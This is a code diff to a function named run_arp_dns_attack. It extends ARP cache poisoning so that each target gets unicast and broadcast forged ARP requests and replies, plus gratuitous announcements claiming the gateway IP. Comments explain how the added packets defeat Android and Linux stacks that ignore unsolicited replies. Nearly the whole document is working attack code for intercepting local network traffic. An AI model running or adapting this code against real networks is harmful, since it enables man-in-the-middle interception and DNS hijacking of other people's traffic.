@@ -196,22 +196,36 @@ def run_arp_dns_attack(
         # Send both an unsolicited reply and a forged request: some stacks
         # ignore unsolicited replies for an existing entry but still update the
         # sender mapping on an ARP request.
+        broadcast = "ff:ff:ff:ff:ff:ff"
+        arp_fields = dict(psrc=params.gateway_ip, hwsrc=attacker_mac)
         poisons[ip] = [
+            # Unicast reply and request addressed to the target.
             scapy["Ether"](src=attacker_mac, dst=mac)
+            / scapy["ARP"](op=2, pdst=ip, hwdst=mac, **arp_fields),
+            scapy["Ether"](src=attacker_mac, dst=mac)
+            / scapy["ARP"](op=1, pdst=ip, hwdst=mac, **arp_fields),
+            # Broadcast ARP request "who has <target>? tell <gateway>" from the
+            # attacker. Some Android/Linux stacks ignore unsolicited unicast
+            # replies for an existing entry, but must process a broadcast ARP
+            # request and learn the sender (gateway) mapping.
+            scapy["Ether"](src=attacker_mac, dst=broadcast)
+            / scapy["ARP"](
+                op=1, pdst=ip, hwdst="00:00:00:00:00:00", **arp_fields
+            ),
+            # Broadcast gratuitous ARP announcement claiming the gateway IP.
+            scapy["Ether"](src=attacker_mac, dst=broadcast)
             / scapy["ARP"](
                 op=2,
-                psrc=params.gateway_ip,
-                pdst=ip,
-                hwdst=mac,
-                hwsrc=attacker_mac,
+                pdst=params.gateway_ip,
+                hwdst=broadcast,
+                **arp_fields,
             ),
-            scapy["Ether"](src=attacker_mac, dst=mac)
+            scapy["Ether"](src=attacker_mac, dst=broadcast)
             / scapy["ARP"](
                 op=1,
-                psrc=params.gateway_ip,
-                pdst=ip,
-                hwdst=mac,
-                hwsrc=attacker_mac,
+                pdst=params.gateway_ip,
+                hwdst="00:00:00:00:00:00",
+                **arp_fields,
             ),
         ]
         return True
